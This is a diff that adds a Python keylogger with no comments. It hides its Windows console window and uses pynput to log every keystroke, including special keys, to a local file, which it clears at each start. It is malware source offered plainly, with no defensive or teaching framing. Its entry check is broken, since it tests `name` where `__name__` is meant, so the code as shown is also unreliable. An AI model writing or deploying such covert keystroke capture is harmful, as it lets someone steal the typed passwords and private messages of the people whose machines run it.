@@ -1,0 +1,56 @@
+import os
+import sys
+import ctypes
+from pynput import keyboard
+
+LOG_FILE = "key_log.txt"
+
+def hide_console():
+    hwnd = ctypes.windll.kernel32.GetConsoleWindow()
+    if hwnd != 0:
+        ctypes.windll.user32.ShowWindow(hwnd, 0)
+
+def write_to_file(key_string):
+    with open(LOG_FILE, "a", encoding="utf-8") as f:
+        f.write(key_string)
+
+def on_press(key):
+    try:
+        current_key = str(key.char)
+    except AttributeError:
+        if key == keyboard.Key.space:
+            current_key = " "
+        elif key == keyboard.Key.enter:
+            current_key = "\n"
+        elif key == keyboard.Key.backspace:
+            current_key = "[BACKSPACE]"
+        elif key == keyboard.Key.tab:
+            current_key = "[TAB]"
+        elif key in [keyboard.Key.shift, keyboard.Key.shift_r]:
+            current_key = "[SHIFT]"
+        elif key in [keyboard.Key.ctrl, keyboard.Key.ctrl_l, keyboard.Key.ctrl_r]:
+            current_key = "[CTRL]"
+        elif key == keyboard.Key.esc:
+            return False
+        else:
+            current_key = f"[{key.name.upper()}]"
+    
+    write_to_file(current_key)
+
+def main():
+    hide_console()
+
+    if os.path.exists(LOG_FILE):
+        try:
+            os.remove(LOG_FILE)
+        except Exception:
+            pass
+
+    with keyboard.Listener(on_press=on_press) as listener:
+        listener.join()
+
+if name == "__main__":
+    try:
+        main()
+    except KeyboardInterrupt:
+        sys.exit(0)
